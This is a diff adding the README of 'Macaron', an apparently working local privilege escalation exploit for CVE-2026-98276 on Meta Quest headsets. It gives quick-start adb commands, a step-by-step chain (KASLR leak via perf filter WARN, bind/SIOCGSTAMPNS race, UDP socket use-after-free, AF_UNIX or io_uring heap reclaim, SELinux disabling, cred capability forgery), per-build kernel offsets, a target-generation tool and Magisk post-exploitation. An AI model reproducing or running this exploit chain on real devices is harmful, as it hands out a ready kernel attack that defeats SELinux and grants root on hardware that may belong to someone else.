@@ -1,0 +1,447 @@
+# Macaron — CVE-2026-98276 Meta Quest Local Privilege Escalation
+
+**Status: WORKING.** Unprivileged `shell` (uid 2000, `u:r:shell:s0`, SELinux Enforcing)
+escalates to uid 0 / gid 0, then restores SELinux to Enforcing cleanly (or, with `-M`,
+starts fuguquest-style Singularity Magisk first). Validated on a pristine shell-domain
+boot with no root-only setup. **Quest 3S, Quest 2 and Quest Pro are statically implemented**
+with their own target JSONs and reclaim selection. **AF_UNIX SOCK_STREAM page-fragment
+reclaim is now the default on every target**; the 5.10 Quest 3/3S targets retain
+`--reclaim io_uring` as an opt-in path. Hardware validation is pending for 3S/2/Pro. See
+[docs/STATIC_VERIFICATION.md](docs/STATIC_VERIFICATION.md).
+A bonus Quest 1 check found its **4.4.205 kernel is not applicable**: UDP bind never sets
+`SOCK_RCU_FREE`, and the image also lacks BTF, `process_preds`, and `selinux_state`; see
+[docs/QUEST1_STATIC_CHECK.md](docs/QUEST1_STATIC_CHECK.md).
+
+| Item | Value |
+|---|---|
+| Primary target | Meta Quest 3 (`eureka`), build `53145330044500520`, Android 14, security patch `2026-10-09` |
+| Kernel | `5.10.252-ge3ce31dc3774 #1 SMP PREEMPT` (aarch64) |
+| Vulnerability | Missing socket lock in `sock_gettstamp()` (`SIOCGSTAMPNS`) racing `bind()` clears `SOCK_RCU_FREE` → UDP socket UAF |
+| Result | uid 0 / gid 0; arbitrary kernel writes → SELinux permissive → cred leak → capability forgery → root |
+| Post-ex | SELinux restored (`initialized=1`, exact policycaps, `enforcing=1`); optional Singularity Magisk (`-M`) |
+| Target data | runtime target JSON (`-t`), **not embedded** — adding a firmware needs no rebuild |
+| Other models | Quest 3S (5.10) and Quest 2 / Quest Pro (4.19) target JSONs included; all use the AF_UNIX stream reclaim by default; statically implemented, hardware validation pending — see [static verification](docs/STATIC_VERIFICATION.md) |
+| Quest 1 (bonus) | **Not supported** — 4.4.205; UDP bind never sets `SOCK_RCU_FREE`; no BTF, `process_preds`, or `selinux_state` — see [Quest 1 static check](docs/QUEST1_STATIC_CHECK.md) |
+
+## Quick start
+
+```bash
+adb push macaron /data/local/tmp/macaron
+adb shell chmod 755 /data/local/tmp/macaron
+adb shell mkdir -p /data/local/tmp/targets
+adb push targets/*.json /data/local/tmp/targets/
+
+# 1. Root + clean up SELinux (policy reload + setenforce 1, no reboot)
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_53145330044500520.json
+
+# 2. Root + Magisk post-ex (Singularity Magisk on tmpfs, no boot patch) + SELinux restored
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_53145330044500520.json -M
+
+# 3. Same as 2 but pass the targets directory; it auto-selects by ro.build.version.incremental
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets -M
+```
+
+`-t` is **required**: the target JSON is read from disk at runtime, so a new firmware
+target is just another JSON in `targets/` (created by the gather script) — no rebuild.
+`targets/` currently contains the Quest 3, Quest 3S, Quest 2 and Quest Pro JSONs; on a
+device the directory auto-selects the matching build. An explicit target file whose
+`device.build_incremental` does not match the connected device is refused before the
+exploit runs.
+
+After a successful run:
+
+```
+[+] ROOT at attempt N (phase2 M, T s)
+[+] uid=0 euid=0 gid=0 egid=0
+[+] root shell:
+uid=0(root) gid=0(root) ... context=u:r:shell:s0
+-rw-r--r-- 1 root root u:object_r:shell_data_file:s0  39 ... /data/local/tmp/macaron_root_proof
+[+] SELinux policy reloaded (1327777 bytes, normal SID-preserving path)
+[+] SELinux restored: enforcing=1 (netpeer=1 openperm=1 extsock=1 alwaysnet=0 cgroup=0 nnp=1 genfs=0 ioctl=0)
+```
+
+With `-M`, the output continues with the Magisk post-ex, `magiskpolicy --live --magisk applied`,
+`magiskd up`, MagiskSU granted to uid 2000/0, and a `su -c 'id; getenforce'` check under
+Enforcing (`uid=0`, `context=u:r:magisk:s0`, `Enforcing`).
+
+## Options
+
+| Option | Meaning |
+|---|---|
+| `-t FILE` / `--target FILE` | target JSON file, or a directory of target JSONs (auto-selects by device build). **Required.** |
+| `-M` / `--magisk` | after root: start Singularity Magisk (tmpfs, no boot patch), install manager if needed, grant MagiskSU to uid 2000/0, then restore SELinux enforcing |
+| `-R` / `--reboot` | reboot via SysRq right after root (skips Magisk/cleanup; the reboot resets SELinux) |
+| `-c CMD` | run CMD as root before Magisk/cleanup (debug) |
+| `-v` | verbose attempt progress |
+| `-a N` | maximum attempts (default from target JSON: 200000) |
+| `-n N`, `-s N`, `-d US`, `-S NS`, `-W NS`, `-P N`, `-r N` | race/grooming tuning (defaults from target JSON) |
+| `-k HEX` | **dev only** — fixed KASLR `_text` base |
+| `-u UID` | **dev only** — drop from a root-launched process to UID |
+| `--reclaim MODE` | `auto` (default), `af_unix`, or `io_uring`; auto prefers the AF_UNIX stream order-3 reclaim and falls back to io_uring only if AF_UNIX is unavailable. `io_uring` forces the older 5.10 path for comparison. |
+
+Default (no `-M`, no `-R`): root, restore SELinux enforcing in memory, exit 0. No reboot
+is needed. `-R` remains available for a full reset / to wipe Magisk's tmpfs.
+
+## Cleanup: what the exploit changes and how it is restored
+
+The exploit never leaves SELinux uninitialized:
+
+- **Phase 1** uses the two hlist writes from the fake-sock `udp_lib_unhash` path:
+  - `skc_node` write stores 0 at `selinux_state+enforcing` → `enforcing=0`,
+    `checkreqprot=0`, `initialized=0` transiently (within the same locked function);
+  - `udp_portaddr_node` write stores a valid pointer whose low byte is `0x01`
+    (`modprobe_path + init_ptr_addend`) at `selinux_state+initialized` → `initialized=1`.
+  - Ordering in `udp_lib_unhash()` is `skc_node` first, then `udp_portaddr_node`, so the
+    final state is **permissive but initialized**, like fuguquest's carrier. The high bytes
+    of the pointer temporarily land in `policycap[]` and are harmless while `enforcing=0`;
+    the side write lands inside the writable `modprobe_path[]` array.
+- **Perf cred leak** runs under permissive SELinux (initialized=1), reading
+  `kmem:kmem_cache_alloc` raw samples for `bytes_req == cred.size`,
+  `bytes_alloc == cred.alloc_size`, `call_site == kbase + prepare_creds_alloc_callsite`.
+- **Phase 2** writes `cred->cap_effective` and `cred->cap_permitted` (pointer masks
+  `…cf` and `…ef`, providing CAP_SETGID/CAP_SETUID and more); the loop calls
+  `setgid(0)` then `setuid(0)`.
+- **Restore (default / after `-M`)**: reload the live SELinux policy
+  (`/sys/fs/selinux/policy` → single write to `/sys/fs/selinux/load`). With `initialized=1`
+  this takes the **normal SID-preserving reload path**: `security_preserve_bools()` converts
+  SIDs, `security_load_policycaps()` restores `policycap[]` and `android_netlink_*` exactly
+  from the policy. Then `setenforce 1` (which also updates the status page). Result:
+  `enforcing=1` with the pristine capability set
+  (`netpeer=1 openperm=1 extsock=1 alwaysnet=0 cgroup=0 nnp=1 genfs=0 ioctl=0`).
+- With `-M`, `magiskpolicy --live --magisk` performs that policy reload (adding Magisk's
+  domain rules); `macaron` checks `/data/local/tmp/sl_result` for `sl_magisk_sepolicy=ok` and
+  skips the stock reload in that case, so the Magisk policy stays installed.
+- The root shell child is a fresh `exec` of `/system/bin/sh` while uid==0, so it has the
+  full capability set (the forged pointer credential does not need full caps for later
+  stages).
+- If, on a failed run, Phase 1 succeeded but root was not obtained, the exploit cannot
+  write the policy (not root); it prints a warning that SELinux is permissive and a reboot
+  restores it.
+
+The permissive-but-initialized design avoids the system_server (`NetworkStats`) crash seen
+when `initialized` was toggled 0→1; final runs show an empty crash buffer.
+
+## Post-exploitation (`-M` / `--magisk`) — fuguquest-style
+
+Modelled on [Henry1887/fuguquest](https://github.com/Henry1887/fuguquest) (`--postex`):
+
+1. `postex/assets/singularity-Magisk.apk` (Singularity Magisk fork, v30.7 / `d5cca8b2`)
+   and `singularity_magisk.sh` are vendored from fuguquest (MIT). They are **embedded in
+   the binary** (not build-specific), extracted to `/data/local/tmp` after root, and the
+   post-ex script is run as the root shell child while SELinux is permissive.
+2. `singularity_magisk.sh` extracts Magisk binaries to `/data/adb/magisk`, installs the
+   manager app if missing, mounts tmpfs at `/debug_ramdisk`, applies Magisk policy
+   (`magiskpolicy --live --magisk`), and drives `--pre-fs-data`, `--service`,
+   `--boot-complete` with `SL_RESTART_ZYGOTE=0` (no zygote restart).
+3. `postex/postex.sh` additionally waits for the package service and retries the manager
+   install (the exploit's brief SELinux toggle can leave `system_server` restarting when
+   singularity first tries `pm install`). It then grants MagiskSU to uid 2000 (adb shell)
+   and uid 0 via `/data/adb/magisk/magisk64 --sqlite`.
+4. `macaron` verifies `sl_magisk_sepolicy=ok`, sets `enforcing=1`, and runs
+   `su -c 'id; getenforce'` to verify root under Enforcing.
+
+Magisk lives on tmpfs and is **not persistent across reboot** (no boot image patch, by
+design — same as fuguquest's Singularity flow). The manager APK remains installed after a
+reboot; the Magisk daemon and `su` are gone until `-M` is run again.
+
+## Target JSON and the gather tool
+
+Kernel-build-specific values live in `targets/*.json` and are read at runtime:
+
+```json
+{
+  "schema": 1,
+  "name": "q3_53145330044500520",
+  "device": { "model": "Quest 3", "codename": "eureka",
+              "build_incremental": "53145330044500520",
+              "kernel_release": "5.10.252-ge3ce31dc3774", ... },
+  "provenance": { "input_sha256": "...", "kernel_sha256": "...", "btf_sha256": "...", ... },
+  "kernel": {
+    "text_static": "0xffffffc008000000",
+    "kaslr_leak_register": "x28",
+    "kaslr_alignment": "0x200000",
+    "features": { "cfi": true, "io_uring": true, "af_unix_stream": true },
+    "symbols": {
+      "ctype": "0x1ee1d38",
+      "sk_data_ready_target": "0x143fb88",
+      "udp_lib_unhash": "0x10b01e8",
+      "udp_prot": "0x28475b8",
+      "init_net": "0x284e840",
+      "selinux_state": "0x29531d8",
+      "modprobe_path": "0x2718790",
+      "prepare_creds_alloc_callsite": "0x20b370", ...
+    }
+  },
+  "structs": {
+    "cred": { "size": "0xa8", "alloc_size": "0xc0",
+              "fields": { "cap_permitted": "0x30", "cap_effective": "0x38" } },
+    "sock_common": { "fields": { "skc_family": "0x10", "skc_portaddr_node": "0x18",
+                                 "skc_prot": "0x28", "skc_net": "0x30",
+                                 "skc_flags": "0x60", "skc_node": "0x68", "skc_refcnt": "0x80" } },
+    "sock": { "fields": { "sk_receive_queue": "0xd0", "sk_rmem_alloc": "0xe8",
+                          "sk_forward_alloc": "0x100", "sk_rcvbuf": "0x10c",
+                          "sk_filter": "0x110", "sk_data_ready": "0x2b8",
+                          "sk_reuseport_cb": "0x2e0" } },
+    "sk_buff_head": { "fields": { "prev": "0x8", "lock": "0x14" } },
+    "inet_sock": { "fields": { "cmsg_flags": "0x356" } },
+    "udp_sock": { "size": "0x4c0" },
+    "selinux_state": { "fields": { "enforcing": "0x0", "checkreqprot": "0x1",
+                                   "initialized": "0x2", "policycap": "0x3",
+                                   "android_netlink_route": "0xb",
+                                   "android_netlink_getneigh": "0xc", ... } }
+  },
+  "heap": { "fake_page_size": "0x8000", "fake_slot_size": "0x4c0", "attr_len": "0x2000" },
+  "exploit": { "pool": 512, "scans": 64, "close_delay_us": 100, "spray": 8,
+               "spin_base_ns": 1700, "spin_step_ns": 25, "spin_period": 21, "timer_ns": 2000,
+               "cap_value_addend": "0x3f", "init_ptr_addend": "0x71",
+               "scratch_addend": "0xe0", "v2_delta": "0x20" }
+}
+```
+
+All pointers are offsets relative to `_text`; KASLR is leaked at runtime. The pointer
+addends place the cap/init pointer values inside `modprobe_path[256]` with the low bytes
+needed by the bitmask/initialized writes; the gather script computes them automatically and
+verifies they fit.
+
+`sk_data_ready_target` is the CFI jump-table stub (`udp_lib_unhash.cfi_jt`) when the kernel
+has Clang CFI, or the direct `udp_lib_unhash` function when CFI is absent. The KASLR leak
+register is emitted per kernel by disassembly (`x28` on 5.10, `x22` on the 4.19 builds).
+Only `selinux_state` fields present in BTF are emitted; the 4.19 layout (32 bytes,
+`enforcing=1`, `initialized=3`) is accepted by the loader.
+`af_unix_stream` advertises the AF_UNIX order-3 reclaim. It is the automatic default;
+`--reclaim io_uring` forces the io_uring SQE path when the target supports it.
+
+### Creating a target JSON from a boot image
+
+```bash
+python3 tools/gather_target.py \
+  --boot /path/to/boot.img \
+  --build 53145330044500520 --name q3_53145330044500520 \
+  --model "Quest 3" --codename eureka --security-patch 2026-10-09 \
+  --out targets
+```
+
+or let it query a connected device (for build/model/patch props, and BTF if the image has
+none):
+
+```bash
+python3 tools/gather_target.py --boot boot.img --device <adb-serial>
+```
+
+What the gather script does:
+
+1. Extracts the kernel from an Android boot image (**v0–v4**; v4 uses kernel offset `0x1000`)
+   or accepts a raw kernel with `--kernel`.
+2. Runs `vmlinux-to-elf` to recover kallsyms symbols from the kernel.
+3. Finds the **embedded BTF** blob in the kernel image (scans for a valid BTF header; falls
+   back to `--btf <file>` or adb-pulling `/sys/kernel/btf/vmlinux`).
+4. Parses BTF with `pahole` for `cred`, `sock_common`, `sock`, `sk_buff_head`, `inet_sock`,
+   `udp_sock`, `selinux_state`.
+5. Computes symbol offsets from `_text`, finds the `kmem_cache_alloc` return address inside
+   `prepare_creds` with `llvm-objdump` (the perf cred-leak callsite), and computes the
+   `modprobe_path` pointer addends. It also selects the `sk_data_ready` target (CFI stub or
+   direct `udp_lib_unhash`), detects the CFI/io_uring/AF_UNIX-stream features, and disassembles
+   `process_preds` to find which register holds `_ctype` for the KASLR leak.
+6. Records build/kernel banner and SHA-256 provenance, then writes `targets/<name>.json`.
+
+Tool overrides: `VMLINUX_TO_ELF`, `LLVM_NM`, `LLVM_OBJDUMP`, `PAHOLE`, `ADB` environment
+variables (defaults: `vmlinux-to-elf` from PATH or `/home/henry/vmlinuxenv/bin/`,
+`llvm-nm`, `llvm-objdump`, `pahole`, `adb`).
+
+The `exploit`/`heap` defaults are tuned for Quest 3 / this chain; `--exploit-tuning` can
+override them, and `--fake-page-size` / `--attr-len` cover different heap geometry.
+`build_incremental` is not stored in the kernel image, so pass `--build` (or `--device`) if
+you want directory auto-selection to work.
+
+### Adding a new firmware without rebuilding Macaron
+
+```bash
+python3 tools/gather_target.py --boot q3_new_boot.img --build <incremental> --name q3_<incremental> --out targets
+adb push targets/q3_<incremental>.json /data/local/tmp/targets/
+adb shell /data/local/tmp/macaron -t /data/local/tmp/targets/q3_<incremental>.json
+# or: adb shell /data/local/tmp/macaron -t /data/local/tmp/targets
+```
+
+The included Quest 2 and Quest Pro targets were generated the same way. They advertise
+`io_uring=false` and `af_unix_stream=true`, so auto-selection uses the AF_UNIX reclaim
+without any rebuild.
+
+## Exploit chain details
+
+1. **KASLR leak (unprivileged).** A malformed perf tracepoint filter (255
+   `common_pid==1` predicates + trailing `&&`) triggers a WARN in `process_preds+0x6c8`;
+   the register named by `targets.kernel.kaslr_leak_register` (`x28` on Quest 3/3S,
+   `x22` on the 4.19 Quest 2/Pro kernels) holds `_ctype`; it is read from the kernel log
+   via `logcat -b kernel` and `_text = reg - targets.kernel.symbols.ctype`.
+2. **Race.** A fresh unbound UDP socket is timestamped while a timerfd-woken `bind()` thread
+   (same CPU 5, higher priority) preempts `SIOCGSTAMPNS` between the `sk_flags` load and
+   store, clearing `SOCK_RCU_FREE`. The bouncer toggles `SO_REUSEADDR` on CPU 4; the flags
+   line is warmed with `getsockopt(SO_TIMESTAMP_OLD)`; the spin sweep uses a golden-ratio
+   bucket permutation.
+3. **UAF + park + reclaim.** A cBPF `SKF_AD_NLATTR` filter parks the RX path (~550 µs) on an
+   8192-byte nla-tiled datagram; the victim socket is closed 100 µs after send; because
+   `SOCK_RCU_FREE` was cleared it frees synchronously and its order-3 32 KB UDP slab page is
+   reclaimed as follows:
+   - **Default on all targets (Quest 3, 3S, 2, Pro):** a 32 KB `AF_UNIX SOCK_STREAM` send
+     allocates an skb with `header_len=0` and one order-3 page fragment; the user buffer is
+     copied into that fragment and the skb stays queued on the receiver, holding the fake
+     page until the RX callback completes. The 4.19 UDP slab is order-3 with 1152-byte
+     objects (28 per slab); the 512-socket pool frees it through SLUB's node-partial path
+     without relying on `SLUB_CPU_PARTIAL`.
+   - **Opt-in 5.10 path (`--reclaim io_uring`):** `io_uring_setup(512,
+     IORING_SETUP_CQSIZE)` SQEs mapped at `IORING_OFF_SQES`, filled with 1216-byte fake
+     `sock` slots. This remains available for the validated Quest 3 chain and comparison.
+4. **Fake socket → hlist writes (CFI-safe on 5.10).** `sk_data_ready =
+   udp_lib_unhash.cfi_jt` (strict Clang CFI valid; on the no-CFI 4.19 kernels it is the
+   direct `udp_lib_unhash` function). `udp_lib_unhash` performs `skc_node` then
+   `udp_portaddr_node` hlist deletions:
+   - Phase 1 writes 0 at `selinux_state+enforcing` and `modprobe_path+init_addend` (low byte
+     `0x01`) at `selinux_state+initialized` → permissive, initialized;
+   - Phase 2 writes `cap_val` to `cred+cap_effective` and `cap_val+v2_delta` to
+     `cred+cap_permitted` → `setgid(0)`, `setuid(0)`.
+5. **Root shell.** A shell exec'd while uid==0 regains the full capability set, writes the
+   pre-created root-owned proof file, optionally runs Magisk post-ex, and restores SELinux.
+
+## Validation
+
+Environment: Quest 3 `eureka`, build `53145330044500520`, Android 14, kernel
+`5.10.252-ge3ce31dc3774 #1 SMP PREEMPT`, security patch `2026-10-09`. Every run started with
+`adb shell` uid 2000, `u:r:shell:s0`, SELinux Enforcing, no `adb root`, no `-k`, no `-u`, no
+kprobes; the final Macaron runs began from a clean Enforcing boot and each non-Magisk run
+left the device clean. The Magisk run was followed by a reboot. Logs are in
+`docs/validation/`.
+
+Historical logs recorded before the Macaron rename retain the old `q3lpe` / `finalN`
+filenames; the final binary is `macaron`.
+
+| Log | Mode | Phase 1 | Root | Result |
+|---|---|---|---|---|
+| `macaron_default_afunix_q3.log` | final `macaron`, `-t <file>` (auto → AF_UNIX default) | attempt 390 (1.60 s) | attempt 743 (phase2 353, 3.05 s) | policy reload, Enforcing restored with exact caps, crash buffer empty, `macaron_root_proof` OK |
+| `macaron_io_uring_override_q3.log` | final `macaron`, `--reclaim io_uring` (opt-in) | attempt 29 (0.12 s) | attempt 90 (0.38 s) | io_uring path still works when explicitly selected |
+| `macaron_magisk_afunix_q3.log` | final `macaron`, `-t <dir> -M` (AF_UNIX default) | attempt 1029 (4.13 s) | attempt 1165 (4.68 s) | fresh Singularity Magisk startup, policy load confirmed, magiskd up, MagiskSU uid 2000/0, `su` uid 0 under Enforcing; clean after reboot |
+| `macaron_default_q3.log` | pre-switch `macaron`, `-t <file>` (auto → io_uring) | attempt 409 (1.68 s) | attempt 620 (2.54 s) | policy reload, Enforcing restored with exact caps, crash buffer empty, `macaron_root_proof` OK |
+| `macaron_afunix_q3.log` | pre-switch `macaron`, `--reclaim af_unix` | attempt 357 (1.44 s) | attempt 846 (3.43 s) | AF_UNIX stream order-3 reclaim works on 5.10 too; cleanup exact |
+| `macaron_dir_4targets_q3.log` | pre-switch `macaron`, `-t <dir>` with all four target JSONs | attempt 141 (0.58 s) | attempt 212 (0.87 s) | auto-selected Quest 3 for build `53145330044500520`; cleanup/proof OK |
+| `macaron_magisk_q3.log` | pre-switch `macaron`, `-t <dir> -M` | attempt 410 (1.68 s) | attempt 551 (2.28 s) | fresh Singularity Magisk startup, policy load confirmed, magiskd up, MagiskSU uid 2000/0, `su` uid 0 under Enforcing; clean after reboot |
+| `final4_default_multitarget.log` | pre-rename binary (runtime-target aware), `-t <file>` | attempt 24 (0.10 s) | attempt 118 (0.50 s) | policy reload (1,345,275 B), Enforcing restored with exact caps, crash buffer empty, proof OK |
+| `final4_dir_autoselect_4targets.log` | `-t <dir>` with all four target JSONs | attempt 983 (4.04 s) | attempt 1044 (4.30 s) | auto-selected Quest 3 target; cleanup/proof OK |
+| `final4_magisk.log` | `-t <file> -M` | attempt 1841 (7.54 s) | attempt 2175 (8.92 s) | Magisk already active from prior run; policy re-read and Enforcing restored; `su` uid 0 under Enforcing; after reboot no `su` |
+| `final3_default_clean_tree.log` | previous binary (pre-multi-target), `-t <file>`, clean boot | attempt 3636 (24.57 s) | attempt 3786 (25.23 s) | policy reload, Enforcing restored with exact caps, crash buffer empty, proof OK; clean boot after showed no `su` (Magisk tmpfs cleared) |
+| `final2_default_run.log` | `-t <file>`, default cleanup | attempt 6129 (31.45 s) | attempt 7815 (38.23 s) | policy reload (1,327,777 B), Enforcing restored with exact caps, crash buffer empty, proof OK |
+| `final2_magisk_run.log` | `-t <dir> -M` (directory auto-select) | attempt 1203 (4.76 s) | attempt 1326 (5.24 s) | Singularity rc=0, magiskd up, manager installed, MagiskSU granted, policy via `magiskpolicy --live`, Enforcing, `su` uid 0 under Enforcing, crash buffer empty |
+| `cleanup4_selinux_reload.log` | dev cleanup test (no Magisk) | attempt 3054 | attempt 4931 | normal policy reload + `setenforce 1`, exact caps, crash buffer empty |
+| `magisk_postex_test.log` | dev Magisk test | attempt 3866 | attempt 3974 | Magisk startup succeeded; manager installed later via `su`; `su` works under Enforcing |
+| `kprobe_fake_path_trace.log` | dev trace | — | — | kprobe proof that the fake socket reaches `udp_lib_unhash` with `pprev=cred+56 next=cap_val ref=0x100` |
+
+The delivered `macaron` binary was built from this tree with `build.sh`; its SHA-256 is
+`50a43a4e37ca9ece04a13658f0cf4ce3eea7968659ce76f6526722ef07a3748a` (see `SHA256SUMS`).
+The Quest 2/Pro targets were not run on the Quest 3; an explicit wrong-build target is
+refused before the exploit executes. The Quest 3S target was not run on Quest 3 either.
+
+Reclaim benchmark (pre-switch `macaron`, Quest 3, 19 runs per mode):
+[`docs/RECLAIM_BENCHMARK.md`](docs/RECLAIM_BENCHMARK.md). AF_UNIX was faster in this sample
+(median root time 3.87 s vs 4.72 s) and completed 19/19 cleanly; io_uring had two device
+reboots in 19 runs. The difference is not statistically conclusive at this sample size, but
+it drove the default switch: `auto` now selects AF_UNIX on every target, while
+`--reclaim io_uring` remains available for the 5.10 path.
+
+## Requirements
+
+- Meta Quest 3 on a build/kernel covered by a target JSON (hardware-validated:
+  `53145330044500520` / `5.10.252-ge3ce31dc3774`). Quest 3S build `4183210031400610`
+  is statically implemented (not hardware-tested). Quest 2 (`52371960030000150`) and
+  Quest Pro (`51583910030000340`) are also statically implemented with the AF_UNIX
+  stream order-3 reclaim, but have not been run on hardware.
+- Target JSON for your firmware, generated by `tools/gather_target.py`.
+- Normal ADB access as `shell` (uid 2000). No root, kprobes or writable system partition.
+- All targets need `CONFIG_PREEMPT=y`, `CONFIG_UNIX`/SOCK_STREAM, order-3 UDP slabs, and
+  `perf_event_paranoid=-1` for the default AF_UNIX path. 5.10 targets also need strict CFI,
+  SLUB with `SLUB_CPU_PARTIAL`, and (only for the optional override) `CONFIG_IO_URING`.
+  The 4.19 targets use the no-CFI direct `udp_lib_unhash` path. `perf_event_paranoid` and
+  SELinux policy are runtime properties not visible in the boot image.
+
+## Caveats
+
+- The SELinux toggle makes the device **permissive** while the exploit runs. The default
+  post-ex restores enforcing in memory; if the exploit fails before root, reboot to restore
+  it. Root is required to write `/sys/fs/selinux/load` and `/sys/fs/selinux/enforce`.
+- `-M` starts Magisk on tmpfs; **a reboot clears Magisk** (the manager app stays installed).
+  The Magisk post-ex intentionally does not patch the boot image (fuguquest Singularity
+  behaviour). `-R` and `-M` are mutually pointless together: `-R` reboots immediately and
+  skips Magisk/cleanup.
+- The exploit briefly toggles system SELinux state; Android's framework may be restarting
+  services while Magisk starts. `postex.sh` waits for the package service and retries the
+  manager install.
+- Files created while SELinux is permissive can end up unlabeled after a reboot. The
+  exploit pre-creates its proof and post-ex files **before** Phase 1 so they keep valid
+  `shell_data_file` labels; it also cannot delete old unlabeled files from earlier
+  development runs.
+- Pointers addends and heap sizes in the target JSON must remain consistent with
+  `modprobe_path` low bytes and the UDP slab order; the target loader validates these
+  invariants and refuses inconsistent JSONs.
+- A development run that wrote `security_hook_heads` (which is `__ro_after_init`) hung the
+  device; the final exploit does not touch it.
+- All targets now default to the AF_UNIX stream order-3 reclaim. Quest 2 and Quest Pro have
+  been statically verified but no 4.19 hardware was available for end-to-end runs. The
+  Quest 3 benchmark (19 runs per mode) had two device reboots on the opt-in io_uring path
+  and none on AF_UNIX; io_uring remains available via `--reclaim io_uring`. The 4.19
+  `selinux_state` layout is supported by the loader; see
+  [docs/STATIC_VERIFICATION.md](docs/STATIC_VERIFICATION.md).
+
+## Repository layout
+
+| Path | Description |
+|---|---|
+| `macaron.c` / `macaron` | final exploit source / static aarch64 binary (post-ex assets embedded; targets not embedded) |
+| `build.sh` | WSL build script (NDK r27.3; `llvm-objcopy` embeds the Magisk assets) |
+| `targets/` | target JSONs: Quest 3 (validated), Quest 3S (static PASS), Quest 2 / Quest Pro (AF_UNIX reclaim, static PASS) |
+| `tools/gather_target.py` | boot image → target JSON gather tool |
+| `postex/postex.sh` | Magisk post-ex driver (adapted from fuguquest) |
+| `postex/assets/` | vendored Singularity Magisk APK + `singularity_magisk.sh`, MIT license, provenance README |
+| `docs/VALIDATION.md`, `docs/validation/` | Quest 3 hardware validation summary and run logs |
+| `docs/STATIC_VERIFICATION.md` | cross-model static verification (Quest 3S/2/Pro) and reclaim analysis |
+| `docs/QUEST1_STATIC_CHECK.md` | bonus Quest 1 (4.4.205) static check — current chain not applicable |
+| `docs/RECLAIM_BENCHMARK.md`, `docs/validation/macaron_bench/` | io_uring vs AF_UNIX benchmark and per-run logs |
+| `docs/PROGRESS.md` | historical engineering log (chronological; earlier sections superseded by this README) |
+| `SHA256SUMS` | checksums of the final binary and key assets |
+
+## Build
+
+```bash
+bash /mnt/c/QuestLPE/cve-2026-98276_exploit/build.sh
+```
+
+requires the NDK at `/home/henry/q3cfw/toolchains/android-sdk/ndk/27.3.13750724` (override
+with `NDK=`). It compiles `macaron.c` with `--target=aarch64-linux-android30 -static -O2
+-pthread`, converts the post-ex assets with `llvm-objcopy -I binary -O
+elf64-littleaarch64`, and links `macaron`. **Target JSONs are not compiled in** — pass `-t` at
+runtime.
+
+## Key offsets (target `q3_53145330044500520`; all live in the target JSON)
+
+| Symbol | Offset from `_text` |
+|---|---|
+| `_text` (static base) | `0xffffffc008000000` |
+| `_ctype` (`x28` KASLR leak) | `0x1ee1d38` |
+| `prepare_creds` allocation callsite | `0x20b370` |
+| `sk_data_ready_target` (`udp_lib_unhash.cfi_jt`) | `0x143fb88` |
+| `udp_prot` | `0x28475b8` |
+| `init_net` | `0x284e840` |
+| `selinux_state` | `0x29531d8` |
+| `modprobe_path` | `0x2718790` |
+| `kptr_restrict` | `0x26fa83c` |
+| `struct cred` size / alloc | `0xa8` / `0xc0` (CAP_PERMITTED `0x30`, CAP_EFFECTIVE `0x38`) |
+| `struct udp_sock` / fake slot | `0x4c0` (1216) |
+| fake reclaim page | `0x8000` (32768) |
+
+## Credits / license
+
+- **fuguquest** by Henry1887 (MIT) — Singularity Magisk post-ex flow and vendored
+  `singularity-Magisk.apk` / `singularity_magisk.sh`; target JSON + gather-script structure
+  inspired by its `targets/*.json` / `port.py`. See `postex/assets/FUGUQUEST_LICENSE` and
+  `postex/assets/README.md`.
+- **Magisk** by topjohnwu and the Singularity fork authors (Magisk is GPLv3).
+- `C:\QuestLPE\cve-2026-98276_description.txt` — CVE-2026-98276 description / upstream fix
+  reference ("net: lock the socket in sock_gettstamp()").
+- `C:\QuestLPE\references\mochi` — Quest 2 reference exploit (its tasklet chain does not
+  work on Quest 3's CFI; the final chain here is different).
